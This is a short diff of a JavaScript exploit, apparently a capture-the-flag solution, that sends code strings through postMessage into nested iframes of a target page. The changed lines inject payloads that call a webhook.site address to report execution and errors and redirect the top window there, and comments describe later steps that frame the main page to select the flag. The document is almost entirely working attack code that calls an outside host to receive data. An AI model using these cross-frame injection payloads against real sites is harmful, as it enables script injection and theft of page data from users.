@@ -70,7 +70,7 @@ const B=m=>{try{fetch('https://webhook.site/a7937d6c-99af-42a3-89d2-4cd6a05c191e
 
         // frame-level probe: which window owns our onmessage handler?
         try { ifr1.contentWindow.postMessage("fetch('https://webhook.site/a7937d6c-99af-42a3-89d2-4cd6a05c191e/?step=lvl0')", '*'); } catch(e) {}
-        ifr1.contentWindow[0].postMessage("top.location='https://webhook.site/a7937d6c-99af-42a3-89d2-4cd6a05c191e/?step=tops'", "*");
+        ifr1.contentWindow[0].postMessage("fetch('https://webhook.site/a7937d6c-99af-42a3-89d2-4cd6a05c191e/?exec=1');try{top.location='https://webhook.site/a7937d6c-99af-42a3-89d2-4cd6a05c191e/?t1'}catch(e){fetch('https://webhook.site/a7937d6c-99af-42a3-89d2-4cd6a05c191e/?err='+encodeURIComponent(String(e)))}", "*");
         try { ifr1.contentWindow[0][0].postMessage("fetch('https://webhook.site/a7937d6c-99af-42a3-89d2-4cd6a05c191e/?step=lvl2')", '*'); } catch(e) {}
         try { ifr1.contentWindow[0][0][0].postMessage("fetch('https://webhook.site/a7937d6c-99af-42a3-89d2-4cd6a05c191e/?step=lvl3')", '*'); } catch(e) {}
         B('probe-done');
@@ -98,7 +98,7 @@ const B=m=>{try{fetch('https://webhook.site/a7937d6c-99af-42a3-89d2-4cd6a05c191e
          */
 
         B('s5');
-        ifr1.contentWindow[0].postMessage("top.location='https://webhook.site/a7937d6c-99af-42a3-89d2-4cd6a05c191e/?step=tops'", "*");
+        ifr1.contentWindow[0].postMessage("fetch('https://webhook.site/a7937d6c-99af-42a3-89d2-4cd6a05c191e/?exec=1');try{top.location='https://webhook.site/a7937d6c-99af-42a3-89d2-4cd6a05c191e/?t1'}catch(e){fetch('https://webhook.site/a7937d6c-99af-42a3-89d2-4cd6a05c191e/?err='+encodeURIComponent(String(e)))}", "*");
 
         /** Steps 6, 10 execute the following:
          *  6. Iframe main page and select flag
